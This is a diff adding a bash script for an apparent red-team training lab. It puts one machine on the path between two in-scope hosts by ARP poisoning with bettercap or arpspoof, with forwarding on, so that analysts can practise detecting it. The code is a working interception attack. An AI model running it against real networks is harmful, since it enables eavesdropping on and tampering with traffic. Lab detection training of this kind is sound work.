@@ -1,0 +1,49 @@
+# summary: step onto the path between two scoped hosts with ARP poisoning (the on-path lesson)
+# runs-on: redteam
+# labs: cyb-p05
+# A red-team play: it puts sen-RT1 on the path between TWO hosts in the loaded
+# scope by answering ARP for each as the other, with forwarding on so their
+# traffic keeps flowing (the analyst then sees one MAC answering for two
+# addresses). It wraps bettercap, or arpspoof (dsniff) as a fallback, pinned
+# to exactly the two addresses. It changes no host's settings; --stop restores
+# the ARP tables by letting them time out and turns forwarding back off.
+#   sudo vela-play arp-path --start --a 10.44.0.61 --b 10.44.0.62
+#   sudo vela-play arp-path --stop
+#   vela-play arp-path --status
+# Options:
+#   --a A   the first host (must be in the scope)
+#   --b B   the second host (must be in the scope)
+# With no --a/--b it uses the first two single hosts in the scope.
+!
+FWD_FILE="$STATE_DIR/forwarding"
+
+play_start() {
+  local a="" b=""
+  while [[ $# -gt 0 ]]; do case "$1" in --a) a="$2"; shift 2 ;; --b) b="$2"; shift 2 ;; *) die "arp-path: unknown option $1" ;; esac; done
+  if [[ -z "$a" || -z "$b" ]]; then
+    mapfile -t h < <(scope_hosts); [[ ${#h[@]} -ge 2 ]] || die "need two hosts; give --a and --b."
+    a="${h[0]}"; b="${h[1]}"
+  fi
+  target "$a"; target "$b"
+  [[ "$a" != "$b" ]] || die "--a and --b must be two different hosts."
+  # On-path needs forwarding between the two; record the old value to restore.
+  cat /proc/sys/net/ipv4/ip_forward > "$FWD_FILE"
+  sysctl -q -w net.ipv4.ip_forward=1 >/dev/null
+  if command -v bettercap >/dev/null; then
+    bg_start arp bettercap -no-colors -eval \
+      "set arp.spoof.targets $a,$b; set arp.spoof.internal true; set arp.spoof.fullduplex true; arp.spoof on"
+  else
+    need_tool arpspoof
+    bg_start arp-a arpspoof -i "$IFACE" -t "$a" "$b"
+    bg_start arp-b arpspoof -i "$IFACE" -t "$b" "$a"
+  fi
+  ok "On the path between $a and $b (forwarding on); watch Vela for one MAC answering for both"
+}
+
+play_stop() {
+  bg_stop arp arp-a arp-b
+  if [[ -r "$FWD_FILE" ]]; then sysctl -q -w "net.ipv4.ip_forward=$(cat "$FWD_FILE")" >/dev/null; rm -f "$FWD_FILE"; fi
+  ok "Stopped; forwarding set back. The hosts' ARP tables recover on their own in a minute."
+}
+
+play_status() { bg_status arp arp-a arp-b; }
